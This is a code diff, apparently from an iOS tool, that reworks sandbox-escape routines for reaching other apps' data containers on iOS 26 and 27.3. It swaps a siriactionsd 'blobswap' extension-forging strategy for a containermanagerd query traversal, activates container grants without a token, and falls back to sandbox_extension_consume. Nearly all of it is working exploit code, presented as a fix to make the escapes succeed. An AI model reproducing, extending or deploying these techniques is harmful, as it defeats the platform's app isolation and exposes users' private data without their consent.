@@ -440,7 +440,18 @@ static int64_t _worseQueryGrant(const char *targetPath, const char *leaseLabel) 
             if (act) {
                 char *token = api->objectCopyToken ? api->objectCopyToken(act) : NULL;
                 bool hasToken = token && token[0] != '\0';
-                bool activated = hasToken && api->objectActivate(act, false);
+                // iOS 26+/27.3: no detachable token — activate directly on the
+                // container object (Regitela geod_query technique).
+                bool activated = api->objectActivate(act, false);
+                if (!activated && hasToken) {
+                    // Fallback: try consume+activate path for older iOS
+                    SBXExtConsumeFunc consumeExt = (SBXExtConsumeFunc)dlsym(RTLD_DEFAULT,
+                                                                            "sandbox_extension_consume");
+                    if (consumeExt) {
+                        int64_t ch = consumeExt(token);
+                        activated = (ch >= 0);
+                    }
+                }
                 free(token);
 
                 int fd = open(targetPath, O_RDONLY | O_DIRECTORY | O_CLOEXEC);
@@ -452,12 +463,15 @@ static int64_t _worseQueryGrant(const char *targetPath, const char *leaseLabel) 
                     xpc_release(xid);
                     return 9100 + i;
                 }
+                // Log even when open fails so we can see which anchors produce results
+                DavizinMCMLog([NSString stringWithFormat:
+                    @"[WQ] %s tok=%d act=%d → open FAIL errno=%d para %s", a->label, hasToken, activated, errno, targetPath]);
                 if (api->objectFree) api->objectFree(act);
             }
         } else {
             void *qErr = api->queryGetLastError ? api->queryGetLastError(q) : NULL;
             int posix = qErr && api->errorGetPOSIX ? api->errorGetPOSIX(qErr) : 0;
-            NSLog(@"[WQ] %s: NULL posix=%d domain=%s", a->label, posix, domain);
+            DavizinMCMLog([NSString stringWithFormat:@"[WQ] %s: NULL posix=%d domain=%s", a->label, posix, domain]);
         }
 
         xpc_release(xid);
@@ -498,48 +512,16 @@ int64_t DavizinGrantContainerAccess(const char *containerPath) {
 
     const char *pathC = [cleanPath UTF8String];
 
-    // Strategy BLOBSWAP (hotd0g): sólo en iOS 27.3+, donde worse_query ya no
-    // existe. Sandbox extension vía siriactionsd + PhotosFileProvider forge.
-    // Timeout duro de 15s: si XPC siriactionsd no contesta, abandonamos y
-    // dejamos que las siguientes estrategias intenten, en vez de colgar la UI.
+    // Strategy WQ first on 27.3+: geod/partDomain traversal via containermanagerd.
+    // On 27.3 Apple patched siriactionsd (blobswap) entirely — try MCM-based
+    // escapes first, which don't depend on XPC at all.
     if (shouldUseBlobswap()) {
-        // Blobswap acepta sólo /private/var/mobile/... — canonicalizar.
-        NSString *bsPath = cleanPath;
-        if ([bsPath hasPrefix:@"/var/mobile/"]) {
-            bsPath = [@"/private" stringByAppendingString:bsPath];
-        }
-        bs_clear_log();
-        NSString *pathCopy = [bsPath copy];
-        __block bool bs_ok = false;
-        // Serializar blobswap: g_proxy/g_conn son static, las 3 llamadas
-        // (root/dir/file) corrían en paralelo y pisaban el estado.
-        static dispatch_queue_t bsQueue;
-        static dispatch_once_t bsQueueOnce;
-        dispatch_once(&bsQueueOnce, ^{
-            bsQueue = dispatch_queue_create("com.davizin.blobswap", DISPATCH_QUEUE_SERIAL);
-        });
-        dispatch_semaphore_t bs_sema = dispatch_semaphore_create(0);
-        dispatch_async(bsQueue, ^{
-            @try {
-                bs_ok = bs_grant([pathCopy UTF8String]);
-            } @catch (NSException *ex) {
-                DavizinMCMLog([NSString stringWithFormat:@"blobswap excepción: %@", ex.reason]);
-            }
-            dispatch_semaphore_signal(bs_sema);
-        });
-        long waitRc = dispatch_semaphore_wait(bs_sema,
-            dispatch_time(DISPATCH_TIME_NOW, (int64_t)(15 * NSEC_PER_SEC)));
-        const char *logC = bs_get_log();
-        if (logC && logC[0]) {
-            DavizinMCMLog([NSString stringWithFormat:@"blobswap log:\n%s", logC]);
-        }
-        if (waitRc != 0) {
-            DavizinMCMLog([NSString stringWithFormat:@"Grant BLOBSWAP para %@: TIMEOUT (>15s), siguiendo con fallbacks", cleanPath]);
-        } else if (bs_ok) {
-            DavizinMCMLog([NSString stringWithFormat:@"Grant BLOBSWAP para %@: OK", cleanPath]);
-            return 8000;
-        } else {
-            DavizinMCMLog([NSString stringWithFormat:@"Grant BLOBSWAP para %@: FAIL", cleanPath]);
+        DavizinMCMLog(@"iOS 27.3+ detectado — probando WQ/geod primero (blobswap/siriactionsd muerto)");
+        // Try WQ (partDomain traversal) FIRST on 27.3+
+        int64_t wqHandle = _worseQueryGrant(pathC, "wq-273");
+        if (wqHandle >= 0) {
+            DavizinMCMLog([NSString stringWithFormat:@"Grant WQ(27.3) para %@: handle=%lld", cleanPath, wqHandle]);
+            return wqHandle;
         }
     }
 
@@ -582,20 +564,18 @@ int64_t DavizinGrantContainerAccess(const char *containerPath) {
                     void *act = api->objectCopy(res);
                     if (act) {
                         char *token = api->objectCopyToken ? api->objectCopyToken(act) : NULL;
-                        bool activated = false;
-                        if (token && token[0] != '\0')
-                            activated = api->objectActivate(act, false);
+                        bool hasToken = token && token[0] != '\0';
+                        // Try activation regardless of token (iOS 26+/27.3 no detachable token)
+                        bool activated = api->objectActivate(act, false);
                         free(token);
-                        if (activated) {
-                            int fd = open(pathC, O_RDONLY | O_CLOEXEC);
-                            if (fd >= 0) {
-                                close(fd);
-                                DavizinMCMLog([NSString stringWithFormat:
-                                    @"Grant MCM C7[%d] f=%d activado → acceso OK para %@", g, fi, cleanPath]);
-                                _storeLease(api, q, act, rtGroups[g], pathC);
-                                xpc_release(xid);
-                                return 9000 + g;
-                            }
+                        int fd = open(pathC, O_RDONLY | O_CLOEXEC);
+                        if (fd >= 0) {
+                            close(fd);
+                            DavizinMCMLog([NSString stringWithFormat:
+                                @"Grant MCM C7[%d] f=%d tok=%d act=%d → acceso OK para %@", g, fi, hasToken, activated, cleanPath]);
+                            _storeLease(api, q, act, rtGroups[g], pathC);
+                            xpc_release(xid);
+                            return 9000 + g;
                         }
                         if (api->objectFree) api->objectFree(act);
                     }
@@ -1358,7 +1338,7 @@ DavizinProbeResult DavizinProbeContainerWriteAccess(NSString *containerPath, NSS
                     if (act) {
                         char *token = api->objectCopyToken ? api->objectCopyToken(act) : NULL;
                         bool hasToken = token && token[0] != '\0';
-                        bool activated = hasToken && api->objectActivate(act, false);
+                        bool activated = api->objectActivate(act, false);
                         free(token);
                         _probeDiagAppend("WQ[%s]t=%d a=%d ", a->label, hasToken, activated);
 
@@ -1430,7 +1410,7 @@ DavizinProbeResult DavizinProbeContainerWriteAccess(NSString *containerPath, NSS
                     if (act) {
                         char *token = api->objectCopyToken ? api->objectCopyToken(act) : NULL;
                         bool hasToken = token && token[0] != '\0';
-                        bool activated = hasToken && api->objectActivate(act, false);
+                        bool activated = api->objectActivate(act, false);
                         free(token);
                         _probeDiagAppend("WQp[%s]t=%d a=%d ", a->label, hasToken, activated);
 
